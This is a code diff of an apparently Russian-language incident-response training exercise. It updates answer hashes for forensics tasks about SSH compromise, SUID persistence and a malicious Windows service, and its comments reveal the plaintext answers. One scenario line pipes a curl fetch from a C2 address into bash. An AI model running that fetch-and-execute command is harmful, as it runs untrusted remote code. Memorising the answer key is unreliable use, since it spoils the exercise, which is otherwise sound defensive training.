@@ -147,19 +147,19 @@ curl -s http://185.220.101.5:8080/beacon?host=$(hostname) | bash`
       {
         id: 'task_c1_1',
         description: 'Какая скомпрометированная учетная запись использовалась для первоначального входа по SSH?',
-        expectedHash: 'c2315c7c15066ee76ef3c135d3afeeafc907d225f1b4b4fa98caec597b84a2d9', // backup_svc
+        expectedHash: 'f91e0420ad2a538afeac602017127c990e291b40fc0f74c9e39aee59e701e423', // backup_svc
         hint: 'Посмотрите первую строку файла /var/log/auth.log'
       },
       {
         id: 'task_c1_2',
         description: 'Укажите полный путь к бинарному файлу, на который злоумышленник установил права SUID (4755) для закрепления привилегий.',
-        expectedHash: '5322bf29d7a4921b3bf2e14d0541a9e6b5d56d19c25b85d4e5ef4c66888938d8', // /usr/local/bin/net_diagnostic
+        expectedHash: '916eaa68bde02d493096d6fde63d7110e4019a3350999c0fd4606d91f165f9ea', // /usr/local/bin/net_diagnostic
         hint: 'Изучите скрипт в /tmp/.hidden_daemon/syncer.sh'
       },
       {
         id: 'task_c1_3',
         description: 'Какой C2 IP-адрес злоумышленника использовался для передачи команд через curl?',
-        expectedHash: 'c90a8314331746a0d3d3836bd78d75815dfb29dd2d5f3cda1458131a99028cbb', // 185.220.101.5
+        expectedHash: '902d1f2abee32c44c79c56f71c4e4f0c88187be53ce2844dbbdfd57c10e6f57b', // 185.220.101.5
         hint: 'Адрес указан в auth.log и в строке curl скрипта syncer.sh'
       }
     ]
@@ -199,16 +199,16 @@ Service Account:  LocalSystem`
       {
         id: 'task_c2_1',
         description: 'Какое имя носит вредоносная служба, установленная в системе (Event ID 7045)?',
-        expectedHash: '2a3e8c777effb8074e36292dce9e2eb7fa2fa58dd9f61b9ba76204a9a337d4a6', // WindowsDefenderUpdateAgent_Helper
+        expectedHash: 'a751702d22df0f48ca2a23be1b0b8bbc66ce8a3d8a15c8f4583b2dcc38e0ca50', // WindowsDefenderUpdateAgent_Helper
         hint: 'Посмотрите поле Service Name в логе'
       },
       {
         id: 'task_c2_2',
         description: 'Какой вредоносный бинарник исполняется от имени LocalSystem?',
-        expectedHash: '0107661230dba1c284a5267d4356e91701edb499b96cc3f120de4e0eec365337', // C:\Users\Public\updater_helper.exe
+        expectedHash: 'de2b29779b74d40b12c386568cb3885d28a3f98fd5ae82bcd74bdbeee549af23', // C:\Users\Public\updater_helper.exe
         acceptedHashes: [
-          '0107661230dba1c284a5267d4356e91701edb499b96cc3f120de4e0eec365337',
-          '3fd16f22e72a7ee16670f3399abaf91561bce98f11d0db1f53a1c16245c55b0c' // c:/users/public/updater_helper.exe
+          'de2b29779b74d40b12c386568cb3885d28a3f98fd5ae82bcd74bdbeee549af23',
+          '4c06500b42e0854c5fc68c8fb2e3330e1dadf6146f27dddbc37a8ed99fd392a6' // c:/users/public/updater_helper.exe
         ],
         hint: 'Поле Service File Name'
       }
